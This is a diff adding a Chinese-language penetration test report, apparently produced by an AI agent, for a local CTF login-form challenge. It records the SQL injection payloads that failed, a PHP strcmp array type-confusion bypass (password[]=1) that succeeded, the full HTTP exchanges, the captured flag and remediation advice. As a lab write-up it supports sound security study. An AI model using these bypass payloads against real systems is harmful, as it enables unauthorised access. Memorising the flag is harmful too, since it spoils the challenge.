@@ -1,0 +1,244 @@
+# CTF 登录表单绕过渗透测试报告
+
+## 1. 概述
+
+### 1.1 任务目标
+
+对目标地址 `http://127.0.0.1:32841/` 完成渗透测试，绕过其登录表单认证，获取最终 flag 值。交付物包括：通过认证的 flag 字符串，以及可复现的绕过路径证据（触发 payload、请求与响应原文）。
+
+### 1.2 执行计划
+
+采用递归式任务分解策略，将渗透测试拆分为以下子任务链：
+
+| 序号 | 子任务 | 方法论对应 |
+|------|--------|-----------|
+| 1-1 | 获取登录页面完整 HTML 响应体与表单结构解析 | 响应体驱动的表单逆向 |
+| 1-2 | SQL 注入认证绕过测试 | H1 假设验证 |
+| 1-3 | 弱凭据与逻辑缺陷绕过测试 | H2 假设验证 |
+| 1-4 | 绕过结果与 flag 最终汇总 | 证据链整合 |
+
+### 1.3 执行结果
+
+渗透测试成功。通过 PHP 类型混淆漏洞绕过认证，获取 flag：
+
+```
+flag{5a33e31a-7627-4044-964f-744917d6ca5f}
+```
+
+---
+
+## 2. 目标环境信息
+
+| 属性 | 值 |
+|------|-----|
+| 目标地址 | http://127.0.0.1:32841/ |
+| 已知端点 | `/`, `/index.php` |
+| HTTP 服务器 | Apache/2.4.25 (Debian) |
+| 后端语言 | PHP/5.6.40 |
+| 页面标题 | AUTH 05 |
+| 表单提交方式 | GET |
+| 表单 action | index.php |
+| 参数名 | username (text), password (password) |
+| 客户端 JS | 无 |
+| 隐藏字段 | 无 |
+| Set-Cookie | 无 |
+
+---
+
+## 3. 子任务执行详情
+
+### 3.1 子任务 1-1：获取登录页面 HTML 响应体与表单结构解析
+
+**执行工具**：do_http_request (2 次调用)
+
+**请求 1**：
+
+```http
+GET /index.php HTTP/1.1
+Host: 127.0.0.1:32841
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+```
+
+**响应 1**：HTTP/1.1 200 OK, Content-Length: 3107
+
+**请求 2**：
+
+```http
+GET / HTTP/1.1
+Host: 127.0.0.1:32841
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+```
+
+**响应 2**：HTTP/1.1 200 OK, Content-Length: 3107
+
+**关键发现**：
+
+- `/` 与 `/index.php` 返回完全相同的 HTML 内容（3107 bytes）。
+- 表单结构：`<form action="index.php" method="GET">`，参数为 `username`（type=text）和 `password`（type=password）。
+- 无 `<script>` 标签、无 hidden input 字段、无 HTML 注释中的凭据线索。
+- 后端技术栈通过响应头确认：`Server: Apache/2.4.25 (Debian)`，`X-Powered-By: PHP/5.6.40`。
+- 无 `Set-Cookie` 响应头，不存在会话管理。
+
+**结论**：认证逻辑完全在服务端实现，绕过必须在服务端输入处理层面寻找缺陷。
+
+---
+
+### 3.2 子任务 1-2：SQL 注入认证绕过测试
+
+**执行工具**：do_http_request (4 次调用)
+
+**测试矩阵**：
+
+| 序号 | 目的 | Payload | HTTP 状态 | Content-Length | 响应内容 |
+|------|------|---------|-----------|----------------|----------|
+| 1 | 负向基线 | `username=wronguser&password=wrongpass` | 200 | 3173 | "Oh Sorry but...you are not the admin :(" |
+| 2 | 布尔恒真绕过 | `username=' OR '1'='1' --&password=anything` | 200 | 3173 | 同基线 |
+| 3 | 无引号闭合变体 | `username=' OR 1=1 -- &password=anything` | 200 | 3173 | 同基线 |
+| 4 | 错误回显探测 | `username=admin'&password=` | 200 | 3173 | 同基线，无 SQL 错误 |
+
+**完整请求与响应示例（基线）**：
+
+```http
+GET /index.php?username=wronguser&password=wrongpass HTTP/1.1
+Host: 127.0.0.1:32841
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+```
+
+```http
+HTTP/1.1 200 OK
+Date: Fri, 11 Dec 2026 03:57:14 GMT
+Server: Apache/2.4.25 (Debian)
+X-Powered-By: PHP/5.6.40
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+Content-Length: 3173
+```
+
+**判定**：H1 假设（SQL 注入认证绕过）被证伪。所有 SQL 注入 payload 响应体与基线完全相同（3173 bytes），无内容差异，无错误回显，无 flag 字符串。后端不存在 SQL 注入点，或输入被严格过滤/预处理。
+
+---
+
+### 3.3 子任务 1-3：弱凭据与逻辑缺陷绕过测试
+
+**执行工具**：do_http_request (5 次调用), cybersecurity-risk (1 次调用)
+
+**测试矩阵**：
+
+| 序号 | 目的 | Payload | HTTP 状态 | Content-Length | 判定 |
+|------|------|---------|-----------|----------------|------|
+| 1 | 默认凭据 | `username=admin&password=admin` | 200 | 3173 | FAIL |
+| 2 | 第二常见凭据 | `username=admin&password=password` | 200 | 3173 | FAIL |
+| 3 | 空参数提交 | `username=&password=` | 200 | 3173 | FAIL |
+| 4 | 双数组类型混淆 | `username[]=1&password[]=1` | 200 | 3173 | FAIL |
+| 5 | 仅 password 数组混淆 | `username=admin&password[]=1` | 200 | 3386 | SUCCESS |
+
+**成功请求**：
+
+```http
+GET /index.php?username=admin&password%5B%5D=1 HTTP/1.1
+Host: 127.0.0.1:32841
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+```
+
+**成功响应关键片段**：
+
+```http
+HTTP/1.1 200 OK
+Date: Fri, 11 Dec 2026 04:00:03 GMT
+Server: Apache/2.4.25 (Debian)
+X-Powered-By: PHP/5.6.40
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+Content-Length: 3386
+```
+
+响应体中包含：
+
+```html
+<br />
+<b>Warning</b>:  strcmp() expects parameter 1 to be string, array given in <b>/var/www/html/index.php</b> on line <b>71</b><br />
+<center><h2>Welcome Admin</h2></center><center><h3>Congratulations, here is the flag: flag{5a33e31a-7627-4044-964f-744917d6ca5f}</h3></center>
+```
+
+**漏洞根因分析**：
+
+后端文件 `/var/www/html/index.php` 第 71 行使用如下逻辑校验密码：
+
+```php
+if (!strcmp($password, $secret)) {
+    // 认证成功分支
+}
+```
+
+在 PHP 5.6 中，`strcmp()` 函数接收到非字符串类型的参数时：
+1. 触发 Warning 但不抛出致命错误，脚本继续执行。
+2. 返回值为 `NULL`。
+3. `NULL` 在布尔上下文中为 falsy。
+4. `!NULL` 求值为 `true`。
+
+因此，当攻击者将 `password` 参数以数组形式传入（`password[]=1`），`$_GET['password']` 在 PHP 中自动解析为 `array(0 => "1")`，传入 `strcmp()` 后返回 `NULL`，`!NULL` 为 `true`，认证判定被绕过。
+
+用户名 `admin` 仍被正确验证（作为字符串参与比较），只有 password 的比较通过类型混淆绕过。这解释了为什么 `username[]=1&password[]=1` 仍然失败——当 username 也为数组时，用户名校验逻辑不匹配导致提前进入失败分支。
+
+**风险落档**：
+
+已通过 `cybersecurity-risk` 工具上报：
+- severity: high
+- type: auth-bypass
+- request-file: `/home/djx/yakit-projects/temp/http-request-2545791663.txt`
+- response-file: `/home/djx/yakit-projects/temp/http-response-1452577137.txt`
+
+---
+
+### 3.4 子任务 1-4：绕过结果与 flag 最终汇总
+
+汇总确认：
+
+- Flag 值：`flag{5a33e31a-7627-4044-964f-744917d6ca5f}`
+- 位置：响应体第 77 行，`<center><h3>Congratulations, here is the flag: flag{...}</h3></center>`
+- 漏洞类型：PHP 类型混淆导致认证绕过
+- 触发输入：`password[]` 参数以数组形式传入
+- 负向对照：基线请求返回 "you are not the admin :("（3173 bytes），成功请求返回 "Welcome Admin" + flag（3386 bytes），差异 213 bytes
+
+---
+
+## 4. 假设验证总表
+
+| 假设 | 描述 | 结果 | 证据摘要 |
+|------|------|------|----------|
+| H1 | SQL 注入认证绕过 | FAIL | 4 组 payload 响应体与基线完全相同（3173 bytes），无错误回显 |
+| H2 | 弱凭据 / 逻辑缺陷 / 类型混淆 | SUCCESS | `password[]=1` 触发 strcmp 类型混淆，返回 flag（3386 bytes） |
+| H3 | 隐藏端点直接访问 | SKIP | H2 已命中主目标，枚举路径冗余未执行 |
+| H4 | 客户端 JS / Cookie / 源码泄露 | FAIL | 无 `<script>` 标签、无 hidden 字段、无 Set-Cookie、无注释线索 |
+
+---
+
+## 5. 结论
+
+本次渗透测试成功绕过目标 `http://127.0.0.1:32841/` 的登录表单认证，获取 flag `flag{5a33e31a-7627-4044-964f-744917d6ca5f}`。
+
+**关键路径**：
+
+1. 通过响应体分析确认表单为 GET 提交，参数为 username/password，无客户端校验。
+2. SQL 注入路径被证伪后，切换至 PHP 逻辑缺陷方向。
+3. 利用 PHP 5.6 `strcmp()` 对数组参数返回 NULL 的特性，通过 `password[]=1` 构造类型混淆绕过认证。
+
+**安全建议**：
+
+1. 使用 `===` 严格比较或显式类型检查替代 `strcmp()` 返回值直接参与逻辑判定。
+2. 对用户输入进行类型校验，拒绝非预期类型（如数组）进入比较函数。
+3. 升级 PHP 版本（5.6 已于 2018 年 EOL），新版对 `strcmp()` 传入非法类型会抛出 `TypeError` 而非仅返回 NULL。
+4. 避免通过 GET 参数传递认证凭据，减少参数污染类攻击面。
+
+---
+
+## 6. 证据文件索引
+
+| 文件 | 路径 |
+|------|------|
+| 成功请求报文 | /home/djx/yakit-projects/temp/http-request-2545791663.txt |
+| 成功响应报文 | /home/djx/yakit-projects/temp/http-response-1452577137.txt |
+| 基线请求报文 | /home/djx/yakit-projects/temp/http-request-3415924327.txt |
+| 基线响应报文 | /home/djx/yakit-projects/temp/http-response-2671579335.txt |
+| 子任务 1-3 执行摘要 | task_1-3_weak_credentials_logic_bypass/task_1_3_weak_credentials_logic_bypass_result_summary.txt |
+| 风险落档 | cybersecurity-risk DB, severity=high, type=auth-bypass |
